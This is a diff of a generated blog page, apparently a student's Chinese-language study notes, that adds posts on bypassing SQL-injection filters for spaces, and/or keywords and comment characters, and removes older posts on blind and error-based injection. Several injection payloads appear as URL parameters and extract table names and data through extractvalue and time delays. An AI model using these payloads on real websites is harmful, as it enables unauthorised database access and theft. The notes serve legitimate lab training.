@@ -77,6 +77,161 @@
       <div class="outer">
         <section id="main">
   
+    <article id="post-SQL的空格过滤绕过" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" class="article-date">
+  <time class="dt-published" datetime="2026-12-10T12:56:09.000Z" itemprop="datePublished">2026-12-10</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/">SQL的空格过滤绕过</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-SQL的空格过滤绕过"><a href="#一-SQL的空格过滤绕过" class="headerlink" title="一.SQL的空格过滤绕过"></a>一.SQL的空格过滤绕过</h1><h2 id="1-源代码"><a href="#1-源代码" class="headerlink" title="1.源代码"></a>1.源代码</h2><p><img src="https://toast145145.github.io/images/image-20261210205740672.png" alt="image-20261210205740672"></p>
+<p>还有空格也被过滤了</p>
+<h2 id="2-方法"><a href="#2-方法" class="headerlink" title="2.方法"></a>2.方法</h2><p>1）+</p>
+<p>2）<img src="https://toast145145.github.io/images/image-20261210223104938.png" alt="image-20261210223104938"></p>
+<p>3）&#x2F;* *&#x2F;（多行注释）</p>
+<p>4）||（or语句将其过滤）</p>
+<p>5）报错注入（实在要空格时，使用||）</p>
+<p>?id&#x3D;1’||extractxml(1,concat(‘~’,database()))||’1’&#x3D;’1</p>
+<p><img src="https://toast145145.github.io/images/image-20261210221714571.png" alt="image-20261210221714571"></p>
+<p>#写的时候注意有没有漏写’</p>
+<p>?id&#x3D;1’||extractvalue(1,concat(‘~’,(select(group_concat(table_name))from(infoorrmation_schema.tables)where(table_schema&#x3D;database()) )))||’1’&#x3D;’1                              （是不能写空格的，是用括号来代替）</p>
+<p><img src="https://toast145145.github.io/images/image-20261210222558409.png" alt="image-20261210222558409"></p>
+<h2 id="————————————–实践————————————"><a href="#————————————–实践————————————" class="headerlink" title="————————————–实践————————————"></a>————————————–实践————————————</h2><p><img src="https://toast145145.github.io/images/image-20261210214729572.png" alt="image-20261210214729572"></p>
+<p><img src="https://toast145145.github.io/images/image-20261210214803994.png" alt="image-20261210214803994"></p>
+<p>这两张图表明即使已经判断 ’ 闭合符是对的了，有可能闭合符不是‘，而是’）（不过知不知道无所谓，都可以注入）</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmy1nxj6p000krwth8w9mas48" data-title="SQL的空格过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-SQL的and和or过滤绕过" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/10/SQL%E7%9A%84and%E5%92%8Cor%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" class="article-date">
+  <time class="dt-published" datetime="2026-12-10T01:17:00.000Z" itemprop="datePublished">2026-12-10</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/10/SQL%E7%9A%84and%E5%92%8Cor%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/">SQL的and和or过滤绕过</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-SQL的and和or过滤绕过"><a href="#一-SQL的and和or过滤绕过" class="headerlink" title="一.SQL的and和or过滤绕过"></a>一.SQL的and和or过滤绕过</h1><h2 id="1-源代码"><a href="#1-源代码" class="headerlink" title="1.源代码"></a>1.源代码</h2><p><img src="https://toast145145.github.io/images/image-20261210092244003.png" alt="image-20261210092244003"></p>
+<p>其中的i是忽略大小写，源代码的意思是如果识别到or和and的无论大小写将其删除</p>
+<h1 id="2-绕过"><a href="#2-绕过" class="headerlink" title="2.绕过"></a>2.绕过</h1><p>1.aNd           Or     大小写绕过（本题有i不行）</p>
+<p>2.anandd    oorr   再写一遍</p>
+<p>3.&amp;&amp; (and)          ||（or）</p>
+<p>4.%26%26 (and)         %7C%7C(or)</p>
+<p>​           </p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84and%E5%92%8Cor%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmy1nxj6n000arwthgpxq78r2" data-title="SQL的and和or过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-SQL注入过滤注释符绕过" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" class="article-date">
+  <time class="dt-published" datetime="2026-12-09T08:59:35.000Z" itemprop="datePublished">2026-12-09</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/">SQL注入过滤注释符绕过</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-SQL注入过滤注释符绕过"><a href="#一-SQL注入过滤注释符绕过" class="headerlink" title="一.SQL注入过滤注释符绕过"></a>一.SQL注入过滤注释符绕过</h1><p>当然是除掉数字型的</p>
+<h1 id="1-原理"><a href="#1-原理" class="headerlink" title="1.原理"></a>1.原理</h1><p>因为防火墙，waf的防护，</p>
+<p><img src="https://toast145145.github.io/images/image-20261209171724323.png" alt="image-20261209171724323"></p>
+<p>最后两行是指：当遇到了#，–(&#x2F;是作为分隔符)时，删掉（用replace来代替）使#–的效果失效</p>
+<h1 id="2-方法"><a href="#2-方法" class="headerlink" title="2.方法"></a>2.方法</h1><h3 id="1"><a href="#1" class="headerlink" title="1."></a>1.</h3><p>?id&#x3D;1’’         可以</p>
+<p>  ?id&#x3D;1’ group by 4’         不可以#4后面是空字符串，但两者没有任何运算，所以语法错误</p>
+<p>  ?id&#x3D;-1’union select 1,2,3’         可以</p>
+<h3 id="2"><a href="#2" class="headerlink" title="2."></a>2.</h3><p>?id&#x3D;1’ and ‘1’&#x3D;’1                 可以</p>
+<p> ?id&#x3D;1’ ,1 and ‘1’&#x3D;’1                不可以#where后面只能是布尔值，不可以有逗号</p>
+<p> ?id&#x3D;1’ group by 4 and ‘1’&#x3D;’1      #不可以#被and给覆盖了，且还有后面的limit0,1</p>
+<p> ?id&#x3D;1’ group by 4,1 and ‘1’&#x3D;’1  可以</p>
+<p> ?id&#x3D;-1’ union select 1,2,3,1 and ‘1’&#x3D;’1      不可以#,1系统看成了有四列，就报错</p>
+<p> ?id&#x3D;-1’ union select 1,2,3 and ‘1’&#x3D;’1             可以</p>
+<p>最好使用and语句，不会像or一样在where中将条件给覆盖了</p>
+<p>但是在union select中是要求列数相同的，如果还是，1 and’1’&#x3D;’1的话会使列数加一而报错</p>
+<p>&lt;img src&#x3D;”http<img src="https://toast145145.github.io/images/image-20261209214059089.png" alt="image-20261209214059089"> alt&#x3D;”image-20261209214059089” style&#x3D;”zoom:50%;” &#x2F;&gt;</p>
+<p>&lt;img src&#x3D;”http<img src="https://toast145145.github.io/images/image-20261209214126363.png" alt="image-20261209214126363"> alt&#x3D;”image-20261209214126363” style&#x3D;”zoom:50%;” &#x2F;&gt;</p>
+<p>这样看来第三行是布尔值，#所以用and时加真条件，用or时加假条件</p>
+<p>就可以在2这个地方进行注入</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" data-id="cmy1nxj6m0004rwthcw7r2jqd" data-title="SQL注入过滤注释符绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
     <article id="post-SQL的cookie注入" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
     <a href="/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" class="article-date">
@@ -118,7 +273,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" data-id="cmy1g64ho000ae8thh9xycyx6" data-title="SQL的HTTPcookie注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" data-id="cmy1nxj6o000drwth3tr6f11t" data-title="SQL的HTTPcookie注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -163,7 +318,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/" data-id="cmy1g64ho0008e8th2255aohw" data-title="SQL的HTTP头referer" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/" data-id="cmy1nxj6n0007rwth0buj9aal" data-title="SQL的HTTP头referer" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -214,7 +369,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84HTTP%E5%A4%B4uagent%E6%B3%A8%E5%85%A5/" data-id="cmy1g64hn0007e8th9uub24ld" data-title="SQL的HTTP头uagent注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84HTTP%E5%A4%B4uagent%E6%B3%A8%E5%85%A5/" data-id="cmy1nxj6n0009rwthd69r1au3" data-title="SQL的HTTP头uagent注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -260,7 +415,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" data-id="cmy1g64ho0009e8thd18w03g1" data-title="SQL的POST 报错注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" data-id="cmy1nxj6o000crwthgoes16lb" data-title="SQL的POST 报错注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -329,7 +484,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-union%E6%B3%A8%E5%85%A5/" data-id="cmy1g64ho000be8th16qpchqf" data-title="SQL的POST union注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-union%E6%B3%A8%E5%85%A5/" data-id="cmy1nxj6n0008rwth0rz4b4rk" data-title="SQL的POST union注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -376,7 +531,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/" data-id="cmy1g64hn0005e8th98w0ahw4" data-title="SQL的DNSlog手动注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/" data-id="cmy1nxj6m0006rwth1mke9li0" data-title="SQL的DNSlog手动注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -424,200 +579,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" data-id="cmy1g64hp000je8th8p6jdsxw" data-title="SQL的注入文件上传" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-SQL的布尔注入" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/12/06/SQL%E7%9A%84%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5/" class="article-date">
-  <time class="dt-published" datetime="2026-12-06T02:28:04.000Z" itemprop="datePublished">2026-12-06</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/12/06/SQL%E7%9A%84%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5/">SQL的盲注</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h1 id="一-布尔盲注"><a href="#一-布尔盲注" class="headerlink" title="一.布尔盲注"></a>一.布尔盲注</h1><p>页面前提条件是：无回返，无报错，只判断输入的值是真是假。</p>
-<h2 id="1-信息："><a href="#1-信息：" class="headerlink" title="1.信息："></a>1.信息：</h2><p>（1）substr(1,2,3)1为字符串，2为字符的位置，3是一次读几个字符</p>
-<p>（2）ascii()将字母转换为数字</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-06-103605.png" alt="屏幕截图-2026-12-06-103605"></p>
-<p>（3）and和union的区别：and是加条件，且必须当左右两边都是正确的，就是过滤行</p>
-<p>​											union是联合注入，要求两边列数相同，类型相匹配。</p>
-<h2 id="2-格式"><a href="#2-格式" class="headerlink" title="2.格式"></a>2.格式</h2><p>?id&#x3D;1’ and ascii(substr(1,2,3)) &gt;&#x3D;100–+        #一次只能输出一个字母，要将2这个地方的值换成2&#x2F;3&#x2F;4这样来一一比较</p>
-<p>作用原理：是通过布尔值true（正确界面）还是false（空白界面）</p>
-<p>  在1是进行找表，列，具体信息</p>
-<p>布尔盲注闭合符的判断：<img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-06-105731.png" alt="屏幕截图-2026-12-06-105731"></p>
-<p>此为单引号闭合符</p>
-<h1 id="二-时间盲注"><a href="#二-时间盲注" class="headerlink" title="二.时间盲注"></a>二.时间盲注</h1><h3 id="1-页面条件："><a href="#1-页面条件：" class="headerlink" title="1.页面条件："></a>1.页面条件：</h3><p>无回返，无报错，无判断输入的值是真是假时，就应该想到时间注入</p>
-<h3 id="2-原理："><a href="#2-原理：" class="headerlink" title="2.原理："></a>2.原理：</h3><p>通过if语句，sleep函数，利用页面加载的时间变化来判断是true还是false,(也就是进阶版的布尔注入)</p>
-<h3 id="3-信息"><a href="#3-信息" class="headerlink" title="3.信息:"></a>3.信息:</h3><p>​	a.if(1,2,3)#1为判断条件，2是当1返回的值是true时所要输出的，3是当1返回的值是false时所要输出的</p>
-<p>​	b.sleep函数：sleep（1）#1为页面要加载的时间（单位是秒）</p>
-<h3 id="4-示例"><a href="#4-示例" class="headerlink" title="4.示例"></a>4.示例</h3><p>?id&#x3D;1’ and if(ascii(substr(database()&gt;&#x3D;100,1,1)),sleep(0),sleep(5))–+    #判断database（）中的第一个字母的ASCII编码是不是大于等于100，是，页面瞬间刷新，否，页面刷新延迟5秒</p>
-<p>看第二个就将100.1.1改为100.2.1</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/06/SQL%E7%9A%84%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5/" data-id="cmy1g64hp000ee8th8echh8ah" data-title="SQL的盲注" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-SQL的报错注入" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/12/05/SQL%E7%9A%84%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" class="article-date">
-  <time class="dt-published" datetime="2026-12-05T07:50:07.000Z" itemprop="datePublished">2026-12-05</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/12/05/SQL%E7%9A%84%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/">SQL的报错注入</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h1 id="一-extractValue-报错注入"><a href="#一-extractValue-报错注入" class="headerlink" title="一.extractValue()报错注入"></a>一.extractValue()报错注入</h1><p>信息：a.concat函数为合并多个值,concat(1,2)会得到12</p>
-<p>​			b.</p>
-<h2 id="1-为什么能使用报错注入？"><a href="#1-为什么能使用报错注入？" class="headerlink" title="1.为什么能使用报错注入？"></a>1.为什么能使用报错注入？</h2><p>因为数据库，后台绝对忠诚的执行，且面对后台没有产生回显，使得黑客可以通过报错代码，得到想要的数据</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-155545.png" alt="屏幕截图-2026-12-05-155545"></p>
-<h2 id="2-原理："><a href="#2-原理：" class="headerlink" title="2.原理："></a>2.原理：</h2><p>了解就行，是用来查询</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-160017.png" alt="屏幕截图-2026-12-05-160017"></p>
-<h2 id="3-用法："><a href="#3-用法：" class="headerlink" title="3.用法："></a>3.用法：</h2><p>通过将查询格式的&#x2F;给写错，就会报错，所以一般在路径做文章</p>
-<p>#注意因为前面是and(连接错误报错的)，不是union(与and相反)，所以不需要查看有多少行</p>
-<p><code>?id=1 and extractValue(dor,concat(0x7e.(select database()))) from xml;</code></p>
-<p>#看a,0x7e是等同于<del>，因为用</del>可能会出现编码问题</p>
-<p><strong><u><em>这里的select database()中的select是多此一举，可以不要，因为是select本身就是一个函数</u></em></strong></p>
-<h1 id="————————–实践——————————"><a href="#————————–实践——————————" class="headerlink" title="————————–实践——————————"></a>————————–实践——————————</h1><h2 id="（1）找表"><a href="#（1）找表" class="headerlink" title="（1）找表"></a>（1）找表</h2><p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-165432.png" alt="屏幕截图-2026-12-05-165432"></p>
-<h2 id="（2）找列"><a href="#（2）找列" class="headerlink" title="（2）找列"></a>（2）找列</h2><p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-165420.png" alt="屏幕截图-2026-12-05-165420"></p>
-<h2 id="（3）查询最终目标"><a href="#（3）查询最终目标" class="headerlink" title="（3）查询最终目标"></a>（3）查询最终目标</h2><p><strong>因为报错注入一次只能返回32个字符</strong></p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-165659.png" alt="屏幕截图-2026-12-05-165659"></p>
-<p>，所以看信息b，则</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-170337.png" alt="屏幕截图-2026-12-05-170337"></p>
-<p>再将1改为31</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-170347.png" alt="屏幕截图-2026-12-05-170347">即可</p>
-<p><u>我在自己写时发现：extractValue中必须是select查询</u></p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-164120.png" alt="屏幕截图-2026-12-05-164120"></p>
-<h1 id="—————————————————————"><a href="#—————————————————————" class="headerlink" title="—————————————————————-"></a>—————————————————————-</h1><p>注意括号问题</p>
-<p>除了函数自带的括号以外，带括号的就是子查询，子查询是用select语句包裹的。</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-06-095226.png" alt="屏幕截图-2026-12-06-095226"></p>
-<h1 id="二-updateXml错误注入"><a href="#二-updateXml错误注入" class="headerlink" title="二.updateXml错误注入"></a>二.updateXml错误注入</h1><p>可以类比extractvalue(),只是表达形式不同，</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-173008.png" alt="屏幕截图-2026-12-05-173008"></p>
-<p>前面最好用1&#x3D;这样的判断句，括号中是三个参数，中间的是报错核心（改变路径为~时会报错）</p>
-<h1 id="三-floor错误注入"><a href="#三-floor错误注入" class="headerlink" title="三.floor错误注入"></a>三.floor错误注入</h1><p>信息： </p>
-<p>rand()函数:随机返回0~1间的小数</p>
-<p>floor()函数：将小数向下取整。</p>
-<p>concat_ws()函数：用第一个符号将后面两个数据连起来</p>
-<p>group by子句：将前面的结果按照子句来分类</p>
-<p>limit：是用来找表的</p>
-<p>substr:找字符串中的字符的</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-214553.png" alt="屏幕截图-2026-12-05-214553">看得懂就行</p>
-<p>实战错误</p>
-<p><img src="https://toast145145.github.io/images/2f18a7f7-e7cd-493f-8d52-b71532f6243b.png" alt="2f18a7f7-e7cd-493f-8d52-b71532f6243b"></p>
-<p>在concat中的1，后面一串要用括号括起来</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/05/SQL%E7%9A%84%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" data-id="cmy1g64hp000ge8thhsqr3ahu" data-title="SQL的报错注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-SQL-less1-的注入讲解" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/12/05/SQL-less1-%E7%9A%84%E6%B3%A8%E5%85%A5%E8%AE%B2%E8%A7%A3/" class="article-date">
-  <time class="dt-published" datetime="2026-12-05T03:15:02.000Z" itemprop="datePublished">2026-12-05</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/12/05/SQL-less1-%E7%9A%84%E6%B3%A8%E5%85%A5%E8%AE%B2%E8%A7%A3/">SQL less1 的注入讲解</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h1 id="一-用union注入拿到靶机中数据库里的所有用户和密码"><a href="#一-用union注入拿到靶机中数据库里的所有用户和密码" class="headerlink" title="一.用union注入拿到靶机中数据库里的所有用户和密码"></a>一.用union注入拿到靶机中数据库里的所有用户和密码</h1><p>基于前面SQL的简单注入，本章将在2，3上做文章</p>
-<p>思路：要想知道靶机中数据库里的所有用户和密码，就要想知道在什么库，怎么表，哪几列是用户和密码。</p>
-<p>了解：a.几个关键数据库，数据表。</p>
-<p>b.group_concat()是发现只能返回一个值，将所有查询的信息放在一行显示</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-112434.png" alt="屏幕截图-2026-12-05-112434"></p>
-<p>table是找所属表的关键，columns是找所属列的关键</p>
-<p>1.查复所在的库：database（）#此为函数，是找到第几列的桥梁，可以不用单独找是什么库（具体看下面）</p>
-<p>2.找表</p>
-<p>由了解a.可打出</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-113300.png" alt="屏幕截图-2026-12-05-113300"></p>
-<p>利用b.将所有数据输出了</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-113921.png" alt="屏幕截图-2026-12-05-113921"></p>
-<p>发现是users这个数据表</p>
-<p>3.找列</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-114712.png" alt="屏幕截图-2026-12-05-114712"></p>
-<p>注意user要将上双引号</p>
-<p>即可得到列名是username和password</p>
-<p>4.查询最终目标</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-115202.png" alt="屏幕截图-2026-12-05-115202"></p>
-<p>看的不是很清楚，在username和password中间加上‘<del>’或“</del>”</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-05-115726.png" alt="屏幕截图-2026-12-05-115726"></p>
-<p>即可</p>
-<h3 id="易错点："><a href="#易错点：" class="headerlink" title="易错点："></a>易错点：</h3><h3 id=""><a href="#" class="headerlink" title=""></a><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-06-162601.png" alt="屏幕截图-2026-12-06-162601"></h3><p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-06-162108.png" alt="屏幕截图-2026-12-06-162108"></p>
-<p>上个图中的（select database()）是只能返回一个值，如果出现多个值时，会报错。所以下图的表达方式更好</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/05/SQL-less1-%E7%9A%84%E6%B3%A8%E5%85%A5%E8%AE%B2%E8%A7%A3/" data-id="cmy1g64hm0002e8the4s22lzu" data-title="SQL less1 的注入讲解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" data-id="cmy1nxj6o000hrwth4gqrbqw2" data-title="SQL的注入文件上传" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -679,23 +641,23 @@
       <ul>
         
           <li>
+            <a href="/2026/12/24/phar%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E8%AE%B2%E8%A7%A3/">phar反序列化漏洞讲解</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%BC%95%E7%94%A8%E7%BB%95%E8%BF%87/">php反序列化的引用绕过</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84weakup%E9%AD%94%E6%9C%AF%E6%96%B9%E6%B3%95%E7%BB%95%E8%BF%87/">php反序列化的weakup魔术方法绕过</a>
+          </li>
+        
+          <li>
             <a href="/2026/12/23/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%AD%97%E7%AC%A6%E4%B8%B2%E9%80%83%E9%80%B8/">php反序列化的字符串逃逸</a>
           </li>
         
           <li>
             <a href="/2026/12/22/php%E7%9A%84%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/">php的反序列化</a>
-          </li>
-        
-          <li>
-            <a href="/2026/12/21/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E7%9A%84%E9%A2%98/">文件上传漏洞的题</a>
-          </li>
-        
-          <li>
-            <a href="/2026/12/14/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">文件上传</a>
-          </li>
-        
-          <li>
-            <a href="/2026/12/12/BUUCTF%E4%B8%AD%E7%9A%84web/">BUUCTF中的web</a>
           </li>
         
       </ul>
